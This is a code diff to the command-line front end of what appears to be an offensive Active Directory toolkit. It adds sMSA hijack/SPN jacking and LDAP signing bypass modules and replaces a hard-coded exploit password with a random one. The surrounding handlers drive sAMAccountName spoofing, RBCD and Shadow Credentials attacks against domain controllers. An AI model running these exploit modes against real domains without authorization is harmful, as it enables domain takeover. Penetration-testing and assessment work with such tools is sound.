@@ -1116,9 +1116,9 @@ enum ExploitAction {
         /// DC sAMAccountName to spoof (e.g. DC01$)
         #[arg(long)]
         dc_sam: String,
-        /// Password for the temporary computer account
-        #[arg(long, default_value = "Exploit123!")]
-        password: String,
+        /// Password for the temporary computer account (random 24 chars if omitted)
+        #[arg(long)]
+        password: Option<String>,
     },
     /// Shadow Credentials -- write msDS-KeyCredentialLink + PKINIT auth
     #[command(alias = "shadow-credentials", alias = "keycred")]
@@ -1135,9 +1135,9 @@ enum ExploitAction {
         /// Attacker computer sAMAccountName (e.g. ATTACKER$)
         #[arg(long)]
         attacker: String,
-        /// Attacker computer password
-        #[arg(long, default_value = "Exploit123!")]
-        password: String,
+        /// Attacker computer password (random 24 chars if omitted)
+        #[arg(long)]
+        password: Option<String>,
     },
     /// Cleanup -- remove artifacts from previous exploits
     Cleanup {
@@ -1150,6 +1150,41 @@ enum ExploitAction {
         /// Computer DN for cleanup (sAMName spoof)
         #[arg(long)]
         computer_dn: Option<String>,
+    },
+    /// CVE-2026-118148 -- sMSA link hijack to SPN jacking (assessment by default)
+    #[cfg(feature = "hunter")]
+    #[command(alias = "smsa", alias = "cve-2026-118148")]
+    SmsaHijack {
+        /// Target sMSA sAMAccountName (default: first sMSA with an SPN)
+        #[arg(long)]
+        victim_smsa: Option<String>,
+        /// Victim host name (default: derived from the sMSA SPN)
+        #[arg(long)]
+        victim_host: Option<String>,
+        /// New host name for the renamed hijack computer
+        #[arg(long)]
+        new_host: Option<String>,
+        /// Target container DN for created computers
+        #[arg(long)]
+        container: Option<String>,
+        /// Actually write to the directory (default: assessment only)
+        #[arg(long, default_value_t = false)]
+        exploit: bool,
+        /// Keep created computer objects instead of deleting them
+        #[arg(long, default_value_t = false)]
+        no_cleanup: bool,
+    },
+    /// CVE-2026-70229 -- LDAP signing bypass via reauthentication (assessment)
+    #[cfg(feature = "hunter")]
+    #[command(
+        alias = "ldap-signing-bypass",
+        alias = "switcheroo",
+        alias = "cve-2026-70229"
+    )]
+    LdapSigningBypass {
+        /// TCP connect timeout in seconds
+        #[arg(long, default_value = "10")]
+        timeout: u64,
     },
 }
 
@@ -4748,6 +4783,12 @@ async fn cmd_edr(_cli: &Cli, action: EdrAction) -> i32 {
     0
 }
 
+fn generate_temp_password() -> String {
+    use rand::distr::SampleString;
+    let mut rng = rand::rng();
+    rand::distr::Alphanumeric.sample_string(&mut rng, 24)
+}
+
 // cmd_exploit -- CVE Exploit handler
 async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
     use overthrone_core::postex::cves;
@@ -4786,6 +4827,90 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
         username.clone()
     };
 
+    // Newer hunter-backed CVE modules manage their own LDAP sessions and run
+    // before the shared LDAP connect below.
+    #[cfg(feature = "hunter")]
+    match &action {
+        ExploitAction::SmsaHijack {
+            victim_smsa,
+            victim_host,
+            new_host,
+            container,
+            exploit,
+            no_cleanup,
+        } => {
+            banner::print_module_banner("CVE-2026-118148 -- sMSA Link Hijack / SPN Jacking");
+            println!(" {} Target DC: {}", ">".bright_black(), dc_ip.cyan());
+            println!(
+                " {} Mode: {}",
+                ">".bright_black(),
+                if *exploit { "EXPLOIT" } else { "assessment (dry-run)" }
+            );
+            let config = overthrone_hunter::attacks::SmsaHijackConfig {
+                dc_ip: dc_ip.clone(),
+                domain: domain.clone(),
+                username: username.clone(),
+                secret: ldap_pass.to_string(),
+                use_hash: has_hash,
+                use_ldaps: false,
+                victim_smsa: victim_smsa.clone(),
+                victim_host: victim_host.clone(),
+                new_host: new_host.clone(),
+                target_container: container.clone(),
+                dry_run: !*exploit,
+                cleanup: !*no_cleanup,
+            };
+            match overthrone_hunter::attacks::exploit_smsa_hijack(&config).await {
+                Ok(result) => {
+                    for line in &result.log {
+                        println!("  {line}");
+                    }
+                    if result.chain_complete || result.ticket_obtained {
+                        banner::print_success("sMSA hijack chain completed");
+                    } else if result.vulnerable {
+                        banner::print_warn("sMSA exposure found -- not exploited");
+                    } else {
+                        banner::print_info("No exploitable sMSA exposure found");
+                    }
+                    return 0;
+                }
+                Err(e) => {
+                    banner::print_fail(&format!("sMSA hijack failed: {e}"));
+                    return 1;
+                }
+            }
+        }
+        ExploitAction::LdapSigningBypass { timeout } => {
+            banner::print_module_banner("CVE-2026-70229 -- LDAP Signing Bypass via Reauth");
+            println!(" {} Target DC: {}", ">".bright_black(), dc_ip.cyan());
+            let config = overthrone_hunter::attacks::LdapSigningBypassConfig {
+                target_dc: dc_ip.clone(),
+                domain: domain.clone(),
+                username: username.clone(),
+                secret: ldap_pass.to_string(),
+                use_hash: has_hash,
+                timeout: *timeout,
+            };
+            let result = overthrone_hunter::attacks::assess_ldap_signing_bypass(&config).await;
+            for line in &result.log {
+                println!("  {line}");
+            }
+            if !result.next_steps.is_empty() {
+                println!("\n  Operator steps:");
+                for step in &result.next_steps {
+                    println!("    {step}");
+                }
+            }
+            if result.vulnerable {
+                banner::print_warn("Target may be exposed to CVE-2026-70229 (patch-level dependent)");
+            } else {
+                banner::print_info("Target not exposed or LDAP 389/TCP closed");
+            }
+            return 0;
+        }
+        _ => {}
+    }
+
     let mut ldap = match overthrone_core::proto::ldap::LdapSession::connect(
         &dc_ip, &domain, &ldap_user, ldap_pass, has_hash,
     )
@@ -4802,6 +4927,7 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
         ExploitAction::SamNameSpoof { dc_sam, password } => {
             banner::print_module_banner("CVE-2021-42278/42287 -- sAMAccountName Spoofing");
             println!(" {} Target DC: {}", ">".bright_black(), dc_sam.cyan());
+            let password = password.unwrap_or_else(generate_temp_password);
             println!(
                 " {} Password: {}",
                 ">".bright_black(),
@@ -4885,6 +5011,12 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
             banner::print_module_banner("RBCD -- Resource-Based Constrained Delegation");
             println!(" {} Target DN: {}", ">".bright_black(), target_dn.cyan());
             println!(" {} Attacker: {}", ">".bright_black(), attacker.cyan());
+            let password = password.unwrap_or_else(generate_temp_password);
+            println!(
+                " {} Password: {}",
+                ">".bright_black(),
+                password.bright_black()
+            );
 
             match cves::exploit_rbcd(&mut ldap, &dc_ip, &domain, &target_dn, &attacker, &password)
                 .await
@@ -4972,6 +5104,11 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
                     }
                 }
             }
+        }
+        #[cfg(feature = "hunter")]
+        ExploitAction::SmsaHijack { .. } | ExploitAction::LdapSigningBypass { .. } => {
+            // Handled above before the shared LDAP connection.
+            0
         }
     }
 }
